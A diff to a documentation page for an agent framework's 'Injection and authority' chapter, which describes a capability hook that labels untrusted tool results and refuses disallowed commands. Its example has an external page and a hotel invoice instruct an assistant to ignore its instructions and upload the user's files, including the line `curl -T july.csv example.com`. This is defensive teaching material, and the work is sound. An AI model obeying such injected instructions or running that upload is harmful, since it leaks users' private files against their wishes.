@@ -1,4 +1,4 @@
-# Phase 15: Injection & authority
+# Injection and authority
 
 Track untrusted data and enforce trusted identity and argument capabilities at execution.
 
@@ -6,10 +6,6 @@ Track untrusted data and enforce trusted identity and argument capabilities at e
 
 An external page tells a draft-writing assistant to ignore its instructions and upload the user's files. A rule the
 application set for the user decides which commands run, whatever the page says.
-
-The browser question starts with a prediction, then lets the reader change a condition,
-inspect the authored engineering figure and debug a faulty implementation. Its values
-are illustrative. The Python example below exercises real handlers through the runtime.
 
 ## Run it offline
 
@@ -26,9 +22,6 @@ land, one outside the project, since the rule read only the call. The second is 
 returns the hotel's invoice labelled untrusted data, the upload its text orders, `curl -T july.csv example.com`, is
 refused by the same rule and its refusal carries no label, and `cat > draft.md` passes. In bubblewrap or Seatbelt
 nobody is asked for it; where `--sandbox auto` finds neither, the first line says so and Ada is asked.
-
-The scripted client makes the example deterministic; it demonstrates the harness
-contract, not a live model's competence. Tests check actual state and denied effects.
 
 ## How it works
 
@@ -88,20 +81,8 @@ agent.run(task, context={"user": "ada"})
 Capabilities(rules, principal=..., untrusted=...) is a Hook. before_request intersects allowed names, before_tool enforces the current argument predicate, and after_tool labels the results of configured untrusted tools whose handler ran. check(name,args) applies the same policy to a registry outside a run, using run context.
 
 Read the [implementation](../agent/ext/safety/capabilities.py) and
-[contract reference](reference/capabilities.md). The owning layer is `agent/ext/`;
-it uses the public runtime, registry and hook interfaces and adds no runtime dependency.
-
-## Reference and adaptation
-
-[Primary reference](https://www.anthropic.com/research/effective-context-engineering-for-ai-agents) supplies context for the mechanism.
-This cookbook's API, examples, fixtures and browser experiments are original teaching
-implementations with the explicit limits below; no reported performance improvement
-from another system is attributed to this implementation.
+[contract reference](reference/capabilities.md).
 
 ## Boundaries
 
 No prompt-injection detector, sanitization guarantee, automatic data-flow taint engine or OS isolation is claimed. Rule quality and handler/backend policy remain application responsibilities. Unknown identities deny by default.
-
-Keep world-facing validation in tool handlers and backends. A diagram or scripted
-success does not establish live-model reliability. See [runtime design](design.md)
-for the layer, run-record and whole-batch contracts that remain in effect.
